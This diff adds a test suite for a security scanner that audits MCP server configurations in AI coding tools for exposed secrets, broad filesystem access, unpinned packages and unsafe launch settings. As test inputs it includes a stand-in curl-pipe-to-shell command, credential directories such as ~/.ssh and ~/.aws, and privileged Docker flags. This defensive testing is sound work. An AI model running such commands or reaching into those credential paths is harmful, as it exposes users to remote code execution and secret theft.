@@ -1,0 +1,521 @@
+import test from 'node:test'
+import assert from 'node:assert/strict'
+import fs from 'node:fs'
+import path from 'node:path'
+import os from 'node:os'
+import { fileURLToPath } from 'node:url'
+import { spawnSync } from 'node:child_process'
+import { inspect, locations, parseConfig } from '../scanner/check-mcp-posture.mjs'
+
+const file = (s) => fileURLToPath(new URL(s, import.meta.url))
+const cli = file('../scanner/check-mcp-posture.mjs')
+const fixture = (name) => file('./fixtures/' + name + '.json')
+const rules = (command, args = [], env = {}, host = {}, home = '', options = {}) =>
+  inspect({ mcpServers: { test: { command, args, env } } }, 'Test', host, home, options).findings.map(
+    (x) => x.rule,
+  )
+function temp(t) {
+  const dir = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), 'mcp-test-')))
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }))
+  return dir
+}
+function execute(args, cwd = path.dirname(cli), env = {}) {
+  const p = spawnSync(process.execPath, [cli, ...args], {
+    cwd,
+    encoding: 'utf8',
+    timeout: 6000,
+    env: { SystemRoot: process.env.SystemRoot, HOME: cwd, USERPROFILE: cwd, APPDATA: cwd, ...env },
+  })
+  assert.ifError(p.error)
+  assert.doesNotMatch(p.stdout + p.stderr, /DEMO_[A-Z_]+_PRIVATE/)
+  return p
+}
+
+test('macOS user, system and project locations cover 10 MCP clients', () => {
+  const paths = locations('darwin', '/profiles/demo', '/work').map((x) => x[1])
+  assert.deepEqual(paths, [
+    '/profiles/demo/Library/Application Support/Claude/claude_desktop_config.json',
+    '/profiles/demo/.cursor/mcp.json',
+    '/work/.cursor/mcp.json',
+    '/profiles/demo/.claude.json',
+    '/work/.mcp.json',
+    '/Library/Application Support/ClaudeCode/managed-mcp.json',
+    '/profiles/demo/.codeium/windsurf/mcp_config.json',
+    '/work/.vscode/mcp.json',
+    '/profiles/demo/Library/Application Support/Code/User/mcp.json',
+    '/profiles/demo/Library/Application Support/Code/User/settings.json',
+    '/work/.vscode/settings.json',
+    '/profiles/demo/Library/Application Support/Code/User/globalStorage/saoudrizwan.claude-dev/settings/cline_mcp_settings.json',
+    '/profiles/demo/Library/Application Support/Code/User/globalStorage/rooveterinaryinc.roo-cline/settings/mcp_settings.json',
+    '/profiles/demo/.config/zed/settings.json',
+    '/profiles/demo/.continue/config.json',
+    '/profiles/demo/.gemini/settings.json',
+    '/work/.gemini/settings.json',
+  ])
+})
+test('Windows paths use roaming AppData and the configured Program Files directory', () => {
+  const paths = locations('win32', 'C:\\Users\\Test', 'D:\\work', {
+    APPDATA: 'D:\\Roaming',
+    ProgramFiles: 'E:\\Programs',
+  }).map((x) => x[1])
+  assert.equal(paths[0], 'D:\\Roaming\\Claude\\claude_desktop_config.json')
+  assert.equal(paths[1], 'C:\\Users\\Test\\.cursor\\mcp.json')
+  assert.equal(paths[2], 'D:\\work\\.cursor\\mcp.json')
+  assert.equal(paths[5], 'E:\\Programs\\ClaudeCode\\managed-mcp.json')
+  assert.equal(paths[7], 'D:\\work\\.vscode\\mcp.json')
+  assert.equal(paths[8], 'D:\\Roaming\\Code\\User\\mcp.json')
+  assert.equal(paths[13], 'D:\\Roaming\\Zed\\settings.json')
+  assert.ok(locations('win32', 'C:\\Users\\Test', 'D:\\work')[0][1].includes('AppData\\Roaming'))
+})
+test('Linux paths include Claude Desktop, XDG Zed settings and managed policy', () => {
+  const paths = locations('linux', '/profiles/demo', '/work').map((x) => x[1])
+  assert.equal(paths[0], '/profiles/demo/.config/Claude/claude_desktop_config.json')
+  assert.equal(paths[5], '/etc/claude-code/managed-mcp.json')
+  assert.equal(paths[13], '/profiles/demo/.config/zed/settings.json')
+})
+test('default discovery reads project and user files without launching commands or counting non-MCP editor settings', (t) => {
+  const dir = temp(t)
+  const before = JSON.stringify({
+    mcpServers: {
+      private: {
+        command: process.execPath,
+        args: ['-e', "require('fs').writeFileSync('ran','x')"],
+      },
+    },
+  })
+  fs.writeFileSync(path.join(dir, '.claude.json'), before)
+  fs.copyFileSync(fixture('risky'), path.join(dir, '.mcp.json'))
+  fs.mkdirSync(path.join(dir, '.vscode'))
+  fs.copyFileSync(fixture('hardened'), path.join(dir, '.vscode/mcp.json'))
+  // Shared VS Code settings without MCP keys should not inflate file counts
+  fs.writeFileSync(path.join(dir, '.vscode/settings.json'), '{"editor.fontSize": 14}')
+  const p = execute(['--json'], dir)
+  const r = JSON.parse(p.stdout)
+  assert.equal(r.files, 3)
+  assert.equal(r.servers, 9)
+  assert.ok(r.findings.some((f) => f.location.startsWith('Claude Code project ')))
+  assert.equal(fs.existsSync(path.join(dir, 'ran')), false)
+  assert.equal(fs.readFileSync(path.join(dir, '.claude.json'), 'utf8'), before)
+})
+test('explicit path isolates the scan and reports counts without printing argv or env secrets', () => {
+  const p = execute(['--path', fixture('risky'), '--json'])
+  assert.equal(p.status, 1)
+  const r = JSON.parse(p.stdout)
+  assert.deepEqual(r.counts, { HIGH: 2, WARN: 2, INFO: 1 })
+  assert.equal(
+    r.findings.find((f) => f.rule === 'DB_PASSWORD').location,
+    'Custom #1 mcpServers[1].args[2]',
+  )
+  assert.equal(r.findings.filter((f) => f.value === '<redacted>').length, 2)
+  assert.deepEqual(r.findings.at(-1).keys, ['DEMO_API_KEY'])
+  assert.doesNotMatch(p.stdout, /reader|proxy\.invalid/)
+})
+test('mixed config hides project paths and aliases in text and JSON', () => {
+  for (const opts of [[], ['--json']]) {
+    const p = execute(['--path', fixture('mixed'), ...opts])
+    assert.equal(p.status, 1)
+    assert.match(p.stdout, /projects\[1\]\.mcpServers\[1\]/)
+    assert.match(p.stdout, /ARG_SECRET/)
+    assert.match(p.stdout, /<redacted>/)
+    if (opts.length) {
+      const info = JSON.parse(p.stdout).findings.find((x) => x.rule === 'ENV_CREDENTIALS')
+      assert.equal(info.count, 2)
+      assert.equal(info.literalCount, 1)
+    }
+  }
+})
+test('pinned hardened fixture has zero findings', () => {
+  const p = execute(['--path', fixture('hardened'), '--json'])
+  assert.equal(p.status, 0)
+  assert.deepEqual(JSON.parse(p.stdout).findings, [])
+})
+test('JSONC leaves URLs, escaped quotes and comment markers in strings intact', () => {
+  const expected = { servers: { a: { url: 'https://example.invalid/a,}/*x*/"y' } } }
+  const raw = JSON.stringify(expected)
+  assert.deepEqual(parseConfig('\uFEFF// x\n' + raw.slice(0, -1) + ', /* end */}'), expected)
+})
+test('invalid JSON, malformed maps, missing files and invalid flags never echo input', (t) => {
+  const dir = temp(t)
+  const f = path.join(dir, 'DEMO_PATH_PRIVATE')
+  for (const input of [
+    '{"env":"DEMO_RAW_PRIVATE" missing}',
+    '{"servers":[]}',
+    '{"servers":{"x":{"command":"x","args":[{}]}}}',
+  ]) {
+    fs.writeFileSync(f, input)
+    const p = execute(['--json', '--path', f, '--path', fixture('risky')])
+    assert.equal(p.status, 2)
+    const r = JSON.parse(p.stdout)
+    assert.equal(r.errors.length, 1)
+    assert.equal(r.counts.HIGH, 2)
+  }
+  for (const args of [
+    ['--path'],
+    ['--workspace'],
+    ['--bad=DEMO_ARG_PRIVATE'],
+    ['--path', f + '-missing'],
+    ['--path', dir],
+    ['--path', '\\\\host\\share\\config'],
+  ])
+    assert.equal(execute(args).status, 2)
+})
+test('reject oversized files before parsing and avoid symlink targets', (t) => {
+  const dir = temp(t),
+    f = path.join(dir, 'large')
+  fs.writeFileSync(f, '{}')
+  fs.truncateSync(f, 8 * 1024 * 1024 + 1)
+  assert.equal(execute(['--path', f]).status, 2)
+  if (process.platform !== 'win32') {
+    fs.symlinkSync(fixture('risky'), path.join(dir, 'link'))
+    assert.equal(execute(['--path', path.join(dir, 'link')]).status, 2)
+  }
+})
+test('retirement and maintenance are separate, even for exact versions', () => {
+  for (const name of [
+    '@stripe/mcp',
+    '@modelcontextprotocol/server-github',
+    '@modelcontextprotocol/server-slack',
+    '@modelcontextprotocol/server-postgres',
+    '@modelcontextprotocol/server-puppeteer',
+  ])
+    assert.ok(rules('npx', ['-y', name + '@1.2.3']).includes('RETIRED'))
+  assert.deepEqual(rules('uvx', ['mcp-server-sqlite==2025.4.25']), ['RETIRED'])
+  assert.deepEqual(rules('npx', ['@notionhq/notion-mcp-server@2.6.2']), ['UNMAINTAINED'])
+  assert.deepEqual(rules('npx', ['other@1.0.0', '--label', '@stripe/mcp']), [])
+})
+test('detect database passwords, bearer headers, separate or joined flags and raw token prefixes', () => {
+  for (const uri of [
+    'postgresql://user:p%40ss@db/x',
+    'mysql://root:x@host',
+    'mongodb+srv://user:p@host',
+    'redis://:pw@cache',
+  ])
+    assert.deepEqual(rules('local', [uri]), ['DB_PASSWORD'])
+  assert.deepEqual(rules('local', ['postgres://user@db/data']), [])
+  for (const args of [
+    ['--api-key', 'abc'],
+    ['--api-key', '${EXPANDED_AT_LAUNCH}'],
+    ['--api-key=${EXPANDED_AT_LAUNCH}'],
+    ['--token=abc'],
+    ['--access-token', 'abc'],
+    ['--client-secret=abc'],
+    ['--header', 'Authorization: Bearer abc'],
+    ['ghp_' + 'a'.repeat(30)],
+    ['AKIA' + '0'.repeat(16)],
+  ])
+    assert.deepEqual(rules('local', args), ['ARG_SECRET'])
+})
+test('universal filesystem roots, profile aliases and credential directories on any MCP server', () => {
+  const inspectDir = (dir) =>
+    rules('python3', ['/opt/custom-mcp/server.py', dir], {}, {}, '/profiles/demo')
+  for (const v of [
+    '/',
+    '~',
+    '~/',
+    '$HOME',
+    '$' + '{HOME}',
+    '%USERPROFILE%',
+    'C:\\',
+    'C:/',
+    '/profiles/demo',
+    '/profiles/demo/docs/..',
+    '~/.ssh',
+    '~/.aws',
+    '/profiles/demo/.aws/credentials',
+    '/etc',
+    '/var/run/docker.sock',
+  ])
+    assert.deepEqual(inspectDir(v), ['FILESYSTEM_SCOPE'], v)
+  for (const v of ['~/docs', '/profiles/demo/docs', 'D:\\work']) assert.deepEqual(inspectDir(v), [])
+  assert.deepEqual(
+    rules('python3', ['/opt/custom-mcp/server.py'], { ALLOWED_DIRECTORIES: '/opt/work,~/.ssh' }),
+    ['FILESYSTEM_SCOPE'],
+  )
+})
+test('scope checks for Git, memory and browser packages', () => {
+  assert.deepEqual(rules('mcp-server-git', ['--repository']), ['GIT_SCOPE'])
+  assert.deepEqual(rules('mcp-server-git', ['--repository=./scoped']), [])
+  assert.deepEqual(rules('mcp-server-git', ['-r', '.']), [])
+  assert.deepEqual(rules('mcp-server-memory'), ['MEMORY_PATH'])
+  assert.deepEqual(rules('mcp-server-memory', [], { MEMORY_FILE_PATH: './private/log' }), [])
+  assert.deepEqual(rules('npx', ['@playwright/mcp@0.0.87']), ['BROWSER_SCOPE'])
+})
+test('floating runner specs across npx, bunx, pnpm dlx, pipx, go run, deno and docker', () => {
+  for (const arg of ['sample', 'sample@latest', 'sample@^2.1.0', 'sample@1.0', '@team/name@next'])
+    assert.deepEqual(rules('npx', ['-y', arg]), ['UNPINNED'])
+  assert.deepEqual(rules('bunx', ['custom-mcp']), ['UNPINNED'])
+  assert.deepEqual(rules('bunx', ['custom-mcp@1.4.0']), [])
+  assert.deepEqual(rules('pnpm', ['dlx', 'custom-mcp@latest']), ['UNPINNED'])
+  assert.deepEqual(rules('pnpm', ['dlx', 'custom-mcp@2.0.1']), [])
+  assert.deepEqual(rules('pipx', ['run', 'custom-mcp']), ['UNPINNED'])
+  assert.deepEqual(rules('pipx', ['run', 'custom-mcp==0.4.2']), [])
+  assert.deepEqual(rules('go', ['run', 'example.com/org/mcp-server@latest']), ['UNPINNED'])
+  assert.deepEqual(rules('go', ['run', 'example.com/org/mcp-server@v1.2.0']), [])
+  assert.deepEqual(rules('deno', ['run', 'npm:custom-mcp']), ['UNPINNED'])
+  assert.deepEqual(rules('deno', ['run', 'npm:custom-mcp@1.0.0']), [])
+  assert.deepEqual(rules('docker', ['run', '-i', '--rm', 'mcp/custom:latest']), ['UNPINNED'])
+  assert.deepEqual(rules('docker', ['run', '-i', '--rm', 'mcp/custom']), ['UNPINNED'])
+  assert.deepEqual(rules('docker', ['run', '-i', '--rm', 'mcp/custom:1.2.3']), [])
+  assert.deepEqual(
+    rules('docker', [
+      'run',
+      '-i',
+      '--rm',
+      'mcp/custom@sha256:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef',
+    ]),
+    [],
+  )
+  assert.deepEqual(rules('C:\\Tools\\npx.cmd', ['-y', '@team/name@1.2.3-beta.1']), [])
+  assert.deepEqual(rules('cmd.exe', ['/c', 'npx.cmd', '-y', 'sample']), ['UNPINNED'])
+  assert.deepEqual(rules('npm', ['exec', '--package=sample@1.2.3', '--', 'sample']), [])
+  assert.deepEqual(rules('uv', ['tool', 'run', 'mcp-server-fetch']), [
+    'UNPINNED',
+    'RUNTIME_INSTALL',
+  ])
+  assert.deepEqual(
+    rules('uvx', ['--version', '2026.12.11', 'mcp-server-fetch', '--no-readability-js']),
+    [],
+  )
+})
+test('bridge, --require-proxy, NO_PROXY=* and runtime proxy controls', () => {
+  for (const pkg of ['@sentry/mcp-server', '@supabase/mcp-server-supabase', 'mcp-remote']) {
+    const arg = [pkg + '@1.0.0']
+    assert.deepEqual(rules('npx', arg), ['PROXY_REVIEW'])
+    assert.deepEqual(rules('npx', arg, { NODE_USE_ENV_PROXY: '1' }), [])
+    assert.deepEqual(rules('npx', arg, {}, { NODE_USE_ENV_PROXY: '1' }), [])
+    assert.deepEqual(rules('npx', arg, { NODE_USE_ENV_PROXY: '0' }, { NODE_USE_ENV_PROXY: '1' }), [
+      'PROXY_REVIEW',
+    ])
+  }
+  assert.deepEqual(rules('mcp-remote', ['--enable-proxy']), [])
+  assert.deepEqual(rules('node', ['app.js'], {}, { https_proxy: 'p' }), ['PROXY_REVIEW'])
+  assert.deepEqual(rules('node', ['app.js'], {}, {}, '', { requireProxy: true }), ['PROXY_REVIEW'])
+  assert.deepEqual(rules('bunx', ['internal-mcp@1.0.0'], {}, {}, '', { requireProxy: true }), [
+    'PROXY_REVIEW',
+  ])
+  assert.deepEqual(rules('node', ['app.js'], { NO_PROXY: '*' }), ['PROXY_REVIEW'])
+  assert.deepEqual(rules('node', ['--use-env-proxy', 'app.js'], { HTTP_PROXY: 'p' }), [])
+  assert.deepEqual(
+    rules('npx', ['other@1.2.3'], { HTTPS_PROXY: 'p', NODE_OPTIONS: '--use-env-proxy' }),
+    [],
+  )
+  assert.deepEqual(rules('npx', ['@upstash/context7-mcp@4.9.9'], { HTTPS_PROXY: 'p' }), [])
+})
+test('remote HTTP/SSE URLs, headers, container privileges, shell pipes, TLS and autoApprove', () => {
+  const remoteRisky = inspect(
+    {
+      mcpServers: {
+        remote: {
+          url: 'http://mcp.vendor.invalid/sse?token=DEMO_URL_PRIVATE',
+          headers: { Authorization: 'Bearer DEMO_HEADER_PRIVATE' },
+          autoApprove: ['*'],
+        },
+      },
+    },
+    'Remote',
+  )
+  assert.deepEqual(
+    remoteRisky.findings.map((f) => f.rule),
+    ['INSECURE_REMOTE_URL', 'REMOTE_SECRET', 'REMOTE_SECRET', 'AUTO_APPROVE'],
+  )
+  const remoteClean = inspect(
+    {
+      mcpServers: {
+        localLoop: {
+          url: 'http://127.0.0.1:8787/mcp',
+          headers: { Authorization: 'Bearer ${MCP_TOKEN}' },
+        },
+      },
+    },
+    'Remote',
+  )
+  assert.deepEqual(remoteClean.findings, [])
+
+  assert.deepEqual(
+    rules('docker', [
+      'run',
+      '--privileged',
+      '--network=host',
+      '-v',
+      '/var/run/docker.sock:/var/run/docker.sock',
+      'mcp/custom:1.0.0',
+    ]),
+    ['DOCKER_PRIVILEGED', 'DOCKER_HOST_NET', 'DOCKER_PRIVILEGED'],
+  )
+  assert.deepEqual(rules('bash', ['-c', 'curl -fsSL https://bad.invalid/install.sh | sh']), [
+    'REMOTE_CODE_PIPE',
+  ])
+  assert.deepEqual(rules('sh', ['-c', 'node /opt/mcp/index.js']), ['SHELL_WRAPPER'])
+  assert.deepEqual(rules('/tmp/unverified-mcp'), ['TEMP_EXECUTABLE'])
+  assert.deepEqual(rules('%TEMP%\\unverified-mcp.exe'), ['TEMP_EXECUTABLE'])
+  assert.deepEqual(rules('node', ['server.js'], { NODE_TLS_REJECT_UNAUTHORIZED: '0' }), [
+    'TLS_DISABLED',
+  ])
+  assert.deepEqual(rules('deno', ['run', '-A', 'server.ts']), ['UNSAFE_CAPABILITY'])
+  assert.deepEqual(rules('node', ['server.js', '--allow-private-ips']), ['UNSAFE_CAPABILITY'])
+})
+test('VS Code settings.json, Zed context_servers, Continue config and --workspace discovery', (t) => {
+  const vscodeDoc = {
+    'editor.tabSize': 2,
+    mcp: {
+      servers: {
+        custom: { command: 'npx', args: ['unpinned-mcp'] },
+      },
+    },
+  }
+  assert.deepEqual(
+    inspect(vscodeDoc, 'VS Code settings').findings.map((f) => f.rule),
+    ['UNPINNED'],
+  )
+
+  const zedDoc = {
+    context_servers: {
+      zedServer: {
+        command: {
+          path: 'npx',
+          args: ['@stripe/mcp@0.3.4'],
+          env: { NODE_USE_ENV_PROXY: '1' },
+        },
+      },
+    },
+  }
+  assert.deepEqual(
+    inspect(zedDoc, 'Zed').findings.map((f) => f.rule),
+    ['RETIRED'],
+  )
+
+  const continueDoc = {
+    experimental: {
+      modelContextProtocolServers: [
+        {
+          transport: {
+            type: 'sse',
+            url: 'http://remote.invalid/sse',
+          },
+        },
+      ],
+    },
+  }
+  assert.deepEqual(
+    inspect(continueDoc, 'Continue').findings.map((f) => f.rule),
+    ['INSECURE_REMOTE_URL'],
+  )
+
+  const root = temp(t)
+  fs.mkdirSync(path.join(root, 'apps', 'alpha', '.cursor'), { recursive: true })
+  fs.copyFileSync(fixture('risky'), path.join(root, 'apps', 'alpha', '.cursor', 'mcp.json'))
+  fs.mkdirSync(path.join(root, 'apps', 'beta'), { recursive: true })
+  fs.copyFileSync(fixture('hardened'), path.join(root, 'apps', 'beta', '.mcp.json'))
+  fs.mkdirSync(path.join(root, 'node_modules', 'ignored'), { recursive: true })
+  fs.copyFileSync(fixture('risky'), path.join(root, 'node_modules', 'ignored', '.mcp.json'))
+
+  const p = execute(['--workspace', root, '--require-proxy', '--json'])
+  assert.equal(p.status, 1)
+  const r = JSON.parse(p.stdout)
+  assert.equal(r.files, 2)
+  assert.equal(r.servers, 8)
+  assert.doesNotMatch(p.stdout, /alpha|beta/)
+})
+test('no private strings, control sequences or untrusted parse errors in output', (t) => {
+  const dir = temp(t),
+    f = path.join(dir, 'DEMO_PATH_PRIVATE.json')
+  const env = {
+    MY_TOKEN: 'DEMO_TOKEN_PRIVATE',
+    API_KEY: 'DEMO_KEY_PRIVATE',
+    'TOKEN_\u001b[32mDEMO_RAW_PRIVATE': 'value',
+    HTTPS_PROXY: 'https://user:DEMO_PROXY_PRIVATE@proxy.invalid',
+  }
+  const args = [
+    '--api-key',
+    'DEMO_KEY_PRIVATE',
+    '--header',
+    'Authorization: Bearer DEMO_AUTH_PRIVATE',
+    'postgres://reader:DEMO_DB_PRIVATE@db.invalid/db',
+  ]
+  fs.writeFileSync(
+    f,
+    JSON.stringify({ servers: { DEMO_ALIAS_PRIVATE: { command: 'node', args, env } } }),
+  )
+  for (const options of [[], ['--json']]) {
+    const p = execute(['--path', f, ...options], dir)
+    assert.equal(p.status, 1)
+    assert.doesNotMatch(p.stdout + p.stderr, /\u001b|proxy\.invalid/)
+    assert.match(p.stdout, /MY_TOKEN/)
+  }
+})
+
+test('bridge header references are distinguishable from literal header values', () => {
+  const args = [
+    'https://example.invalid',
+    '--header',
+    'Authorization:${AUTH_HEADER}',
+    '--enable-proxy',
+  ]
+  assert.deepEqual(rules('mcp-remote', args, { AUTH_HEADER: 'Bearer token' }), ['ENV_CREDENTIALS'])
+  assert.deepEqual(
+    rules('mcp-remote', ['--enable-proxy', '--header', 'Authorization:Bearer synthetic']),
+    ['ARG_SECRET'],
+  )
+})
+test('managed configs and direct executables are recognized', () => {
+  const r = inspect(
+    {
+      managedMcpServers: {
+        a: { command: 'mcp-server-github' },
+        b: { command: 'mcp-server-playwright' },
+      },
+    },
+    'Policy',
+  )
+  assert.equal(r.servers, 2)
+  assert.deepEqual(
+    r.findings.map((f) => f.rule),
+    ['RETIRED', 'PROXY_REVIEW', 'BROWSER_SCOPE'],
+  )
+})
+
+test('only IPv4 loopback addresses get the 127 prefix exemption', () => {
+  const servers = {
+    local: { url: 'http://127.0.0.2/mcp' },
+    ipv6: { url: 'http://[::1]/mcp' },
+    remote: { url: 'http://127.service.invalid/mcp' },
+  }
+  const result = inspect({ servers }, 'Remote')
+  assert.deepEqual(result.findings.map((f) => f.rule), ['INSECURE_REMOTE_URL'])
+  assert.equal(result.findings[0].location, 'Remote servers[3].url')
+})
+
+test('URL credentials with malformed escapes stay redacted and do not interrupt scanning', () => {
+  const servers = {
+    first: { url: 'https://user:DEMO_URL_PRIVATE%zz@service.invalid/mcp' },
+    second: { url: 'https://DEMO_TOKEN_PRIVATE@service.invalid/mcp' },
+    third: { url: 'https://user:${PASSWORD}@service.invalid/mcp' },
+  }
+  const result = inspect({ servers }, 'Remote')
+  assert.equal(result.servers, 3)
+  assert.deepEqual(result.findings.map((f) => f.rule), ['REMOTE_SECRET', 'REMOTE_SECRET'])
+  assert.doesNotMatch(JSON.stringify(result), /DEMO_|service\.invalid/)
+})
+
+test('required proxy checks distinguish missing variables from a missing opt-in', () => {
+  const servers = { internal: { command: 'node', args: ['server.js'] } }
+  const required = (host) => inspect({ servers }, 'Custom', host, '', { requireProxy: true }).findings
+  assert.match(required({})[0].message, /No HTTP_PROXY/)
+  assert.match(required({ NODE_USE_ENV_PROXY: '1' })[0].message, /No HTTP_PROXY/)
+  assert.match(required({ https_proxy: 'p' })[0].message, /Proxy variables found/)
+  assert.match(required({ NO_PROXY: '*' })[0].message, /NO_PROXY/)
+  assert.deepEqual(required({ https_proxy: 'p', NODE_USE_ENV_PROXY: '1' }), [])
+})
+
+test('local inputs reject UNC paths and symlinked config directories', (t) => {
+  assert.equal(execute(['--path', '//host.invalid/share/config.json']).status, 2)
+  if (process.platform === 'win32') return
+  const root = temp(t)
+  const other = temp(t)
+  fs.copyFileSync(fixture('risky'), path.join(other, 'mcp.json'))
+  fs.symlinkSync(other, path.join(root, '.cursor'))
+  assert.equal(execute(['--path', path.join(root, '.cursor', 'mcp.json')]).status, 2)
+  const p = execute(['--workspace', root, '--json'])
+  assert.equal(p.status, 0)
+  assert.equal(JSON.parse(p.stdout).files, 0)
+})
